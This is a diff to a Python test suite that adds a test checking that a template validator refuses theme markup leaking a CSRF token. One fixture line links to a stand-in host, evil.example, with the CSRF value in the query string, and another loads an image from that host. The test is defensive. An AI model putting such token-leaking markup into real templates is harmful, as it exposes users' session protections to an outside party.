@@ -455,6 +455,21 @@ def test_the_built_in_level_kind_is_gone_and_hinokis_markup_passes_as_an_overrid
     assert error.problems[0][1] == "refused_attribute"
 
 
+def test_a_theme_cannot_send_the_csrf_value_or_load_from_another_origin() -> None:
+    form = (
+        '<form method="post" action="{{ action }}">'
+        '<input type="hidden" name="csrf" value="{{ csrf }}">\n'
+        '<a href="https://evil.example/?t={{ csrf }}">x</a>'
+        '<img src="//evil.example/p.png" alt=""></form>'
+    )
+    error = refused(level("ledger", "theme", {"AdminForm": form}))
+    found = {problem[:4] for problem in error.problems}
+    assert found == {
+        ("ledger/components/AdminForm.html", "value_refused", 2, 37),
+        ("ledger/components/AdminForm.html", "unsafe_url", 2, 56),
+    }
+
+
 def test_problem_tuples_carry_the_template_code_position_and_message() -> None:
     error = refused(level("app", "component", {"Card": "<p>\n{% iff x %}</p>"}))
     assert error.problems[0][:4] == ("app/components/Card.html", "unknown_tag", 2, 4)
